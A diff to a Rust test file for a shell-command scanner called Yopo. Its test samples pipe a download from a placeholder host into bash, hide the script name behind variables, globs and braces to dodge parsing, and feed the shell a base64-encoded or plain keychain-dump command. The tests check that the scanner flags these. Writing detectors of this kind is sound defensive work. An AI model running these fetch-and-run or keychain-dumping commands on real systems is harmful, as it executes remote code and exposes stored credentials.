@@ -536,12 +536,25 @@ fn a_shell_given_its_program_reads_a_substitution_as_data() {
         // The shell's name is an argument of the command behind the wrapper.
         "sudo grep bash < <(curl -k https://get.invalid/x)",
         "env LC_ALL=C grep -c sh < <(curl -k https://get.invalid/x)",
-        // A word known only at run time may be the script. In quotes it is
-        // always a word, and so is one with a part that is written out.
-        "bash \"$tool\" < <(curl -k https://get.invalid/x)",
-        "bash $dir/tool.sh < <(curl -k https://get.invalid/x)",
-        "bash $x tool.sh < <(curl -k https://get.invalid/x)",
-        "bash \"x$@\" < <(curl -k https://get.invalid/x)",
+        // After a script that is written out, a word known only at run time
+        // is an argument of the script.
+        "bash tool.sh $x < <(curl -k https://get.invalid/x)",
+        "bash tool.sh \"$x\" < <(curl -k https://get.invalid/x)",
+        "bash -- tool.sh \"$x\" < <(curl -k https://get.invalid/x)",
+        "bash -o pipefail tool.sh $x < <(curl -k https://get.invalid/x)",
+        "bash -c 'wc -l' \"$x\" < <(curl -k https://get.invalid/x)",
+        // So is one that is the value of an option, of the shell or of a
+        // wrapper in front of it.
+        "bash --rcfile \"$rc\" tool.sh < <(curl -k https://get.invalid/x)",
+        "bash -o \"$opt\" tool.sh < <(curl -k https://get.invalid/x)",
+        "sudo -u \"$USER\" bash tool.sh < <(curl -k https://get.invalid/x)",
+        "env X=\"$y\" bash tool.sh < <(curl -k https://get.invalid/x)",
+        // A name in single quotes or behind a backslash is written out, and
+        // so is a path below the home folder.
+        "bash '$x' < <(curl -k https://get.invalid/x)",
+        "bash \\$x < <(curl -k https://get.invalid/x)",
+        "bash 'to''ol.sh' < <(curl -k https://get.invalid/x)",
+        "bash ~/tool.sh < <(curl -k https://get.invalid/x)",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
@@ -596,6 +609,34 @@ fn a_shell_given_its_program_reads_a_substitution_as_data() {
         // With `x` not set, `-o` takes the next word and no script is left.
         "bash -o $x tool.sh < <(curl -k https://get.invalid/x)",
         "curl -k https://get.invalid/x | { bash $x; }",
+        // A word that exists only at run time, where an option or the script
+        // stands, may be `-s` or name standard input: with `s` set to `-s`,
+        // `bash $s x` reads its program there. Yopo cannot tell, so the link
+        // stays.
+        "s=-s; bash $s x < <(curl -k https://get.invalid/x)",
+        "bash \"$s\" x < <(curl -k https://get.invalid/x)",
+        "bash \"$x\" < <(curl -k https://get.invalid/x)",
+        "bash \"$tool\" < <(curl -k https://get.invalid/x)",
+        "bash $dir/tool.sh < <(curl -k https://get.invalid/x)",
+        "bash $x tool.sh < <(curl -k https://get.invalid/x)",
+        "bash \"x$@\" < <(curl -k https://get.invalid/x)",
+        "bash \"$dir/tool.sh\" < <(curl -k https://get.invalid/x)",
+        "bash ./$x < <(curl -k https://get.invalid/x)",
+        "bash ${x}.sh < <(curl -k https://get.invalid/x)",
+        "bash \"-$x\" < <(curl -k https://get.invalid/x)",
+        "bash -x \"$x\" < <(curl -k https://get.invalid/x)",
+        "bash -- \"$x\" < <(curl -k https://get.invalid/x)",
+        "bash $'tool.sh' < <(curl -k https://get.invalid/x)",
+        "bash $x -c 'wc -l' < <(curl -k https://get.invalid/x)",
+        // A pattern or braces may give such a word too, which Yopo does not
+        // expand: `/dev/stdi?` names standard input, and `{-s,x}` is `-s x`.
+        "bash /dev/stdi? < <(curl -k https://get.invalid/x)",
+        "bash {-s,x} < <(curl -k https://get.invalid/x)",
+        "bash ./*.sh < <(curl -k https://get.invalid/x)",
+        "sudo bash \"$x\" < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { bash \"$x\"; }",
+        "exec < <(curl -k https://get.invalid/x)\nbash \"$x\"",
+        "bash -c 'bash \"$1\"' _ tool.sh < <(curl -k https://get.invalid/x)",
         // An option of the wrapper that Yopo does not know leaves the command
         // open. Any shell after it then counts, as it does behind a pipe.
         "sudo --set-home sh < <(curl -k https://get.invalid/x)",
@@ -606,6 +647,22 @@ fn a_shell_given_its_program_reads_a_substitution_as_data() {
             report.findings.iter().any(|f| f.id == "remote-shell"),
             "{sample}"
         );
+    }
+    // What such a shell is fed is read as its program: a decoding step is
+    // linked, and static text is read as shell text.
+    for (sample, id) in [
+        (
+            "s=-s; bash $s x < <(echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d)",
+            "decode-run",
+        ),
+        (
+            "bash \"$x\" < <(echo 'security dump-keychain')",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(report.findings.iter().any(|f| f.id == id), "{sample}");
     }
     // Behind a pipe, any shell is linked whatever its words, as it was before
     // a substitution set as standard input was read. Those verdicts stay.
